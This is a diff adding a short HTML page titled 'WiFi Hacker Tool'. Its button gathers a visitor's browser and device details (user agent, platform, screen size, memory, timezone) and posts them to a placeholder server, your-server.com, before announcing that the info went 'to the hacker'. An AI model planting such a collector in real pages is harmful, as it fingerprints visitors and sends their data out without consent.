@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>WiFi Hacker Tool</title>
+  <style>
+    body {
+      background: black;
+      color: white;
+      font-family: monospace;
+      text-align: center;
+      padding-top: 20%;
+    }
+  </style>
+</head>
+<body>
+  <h1>WiFi Hacker Tool</h1>
+  <p>Click to send your info to the hacker.</p>
+  <button onclick="sendDeviceInfo()">Send Info</button>
+
+  <script>
+    function sendDeviceInfo() {
+      const deviceInfo = {
+        userAgent: navigator.userAgent,
+        platform: navigator.platform,
+        language: navigator.language,
+        screenResolution: screen.width + "x" + screen.height,
+        deviceMemory: navigator.deviceMemory,
+        hardwareConcurrency: navigator.hardwareConcurrency,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        // You can add more fields as needed
+      };
+
+      // Send to your server (replace with your server URL)
+      fetch('https://your-server.com/collect', {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify(deviceInfo)
+      }).then(response => {
+        alert("Your info has been sent to the hacker!");
+      });
+    }
+  </script>
+</body>
+</html>
